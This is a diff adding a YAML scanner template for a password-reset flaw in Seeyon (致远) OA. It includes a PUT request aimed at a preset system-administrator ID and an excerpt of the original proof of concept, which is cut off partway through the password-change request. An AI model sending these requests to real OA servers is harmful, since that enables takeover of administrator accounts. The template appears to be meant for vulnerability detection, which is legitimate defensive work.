@@ -1,0 +1,115 @@
+Id:
+VulnIde: 'vuln-Tss-5272'
+Name: '致远OA-ucpcLogin密码重置漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: PUT
+    Url: '/seeyon/rest/orgMember/-7273032013234748168/password/share.do'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:123.0) Gecko/20100101 Firefox/123.0
+      Accept: */*
+      Cookie: JSESSIONID=3891CB3E3CA435C599001E4F03A335B0; loginPageURL=
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      success
+      成功
+      reset
+      修改成功
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-640'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】致远OA-ucpcLogin密码重置漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E致远OA-ucpcLogin密码重置漏洞%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E/** * 系统管理员预置ID * @deprecated 角色角色化后，废弃不再使用 */
+   public static final Long SYSTEM_ADMIN_ID = -7273032013234748168L;
+  /** * 审计管理员预置ID * @deprecated 角色角色化后，废弃不再使用，8.1后可能删除
+  */ public static final Long AUDIT_ADMIN_ID = -4401606663639775639L;
+  /** * 集团管理员预置ID * @deprecated 角色角色化后，废弃不再使用，8.1后可能删除 */
+   public static final Long GROUP_ADMIN_ID = 5725175934914479521L;
+  %3C/pre%3E
+  %3Cp%3E构造根据预制id数据包获取登录名%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPUT /seeyon/rest/orgMember/-7273032013234748168/password/share.do HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:123.0) Gecko/20100101 Firefox/123.0
+  Accept: */*
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate, br
+  Connection: close
+  Cookie: JSESSIONID=3891CB3E3CA435C599001E4F03A335B0; loginPageURL=
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/c5cf82fe-e0ac-413c-9dc7-b2a0f9e15e9c" alt="image"%3E%3C/p%3E
+  %3Ch2%3E构造数据包更改密码%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /seeyon/rest/authentication/ucpcLogin?login_username=system&login_pa
+  
+  【判定依据】业务操作返回成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-8595）
+Solution: |-
+  关键业务操作增加服务端二次校验与风控，验证码/限流防自动化利用。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108595
+  https://github.com/wy876/POC/assets/139549762/c5cf82fe-e0ac-413c-9dc7-b2a0f9e15e9c
+  https://github.com/wy876/POC/assets/139549762/6b5f019d-6a30-42d7-9f8b-787a072b5848
+  https://github.com/wy876/POC/assets/139549762/05232b2a-c6a5-41ef-b695-0714a28f567e
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 致远OA-ucpcLogin密码重置漏洞
+    Description: |
+      【语料描述】致远OA-ucpcLogin密码重置漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E致远OA-ucpcLogin密码重置漏洞%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E/** * 系统管理员预置ID * @deprecated 角色角色化后，废弃不再使用 */
+       public static final Long SYSTEM_ADMIN_ID = -7273032013234748168L;
+      /** * 审计管理员预置ID * @deprecated 角色角色化后，废弃不再使用，8.1后可能删除
+      */ public static final Long AUDIT_ADMIN_ID = -4401606663639775639L;
+      /** * 集团管理员预置ID * @deprecated 角色角色化后，废弃不再使用，8.1后可能删除 */
+       public static final Long GROUP_ADMIN_ID = 5725175934914479521L;
+      %3C/pre%3E
+      %3Cp%3E构造根据预制id数据包获取登录名%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPUT /seeyon/rest/orgMember/-7273032013234748168/password/share.do HTTP/1.1
+      Host: {{Hostname}}
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.15; rv:123.0) Gecko/20100101 Firefox/123.0
+      Accept: */*
+      Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+      Accept-Encoding: gzip, deflate, br
+      Connection: close
+      Cookie: JSESSIONID=3891CB3E3CA435C599001E4F03A335B0; loginPageURL=
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="https://github.com/wy876/POC/assets/139549762/c5cf82fe-e0ac-413c-9dc7-b2a0f9e15e9c" alt="image"%3E%3C/p%3E
+      %3Ch2%3E构造数据包更改密码%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /seeyon/rest/authentication/ucpcLogin?login_username=system&login_pa
+      
+      【判定依据】业务操作返回成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-8595）
+    Solution: |
+      关键业务操作增加服务端二次校验与风控，验证码/限流防自动化利用。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Business Logic Vulnerability (xsssql aid-8595)
+    Description: |
+      [Corpus] Business Logic Vulnerability in the component described by the article (aid-8595). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Add server-side revalidation and risk control to critical operations; use CAPTCHA/rate limiting against automation.
+    AffectedProducts: ""
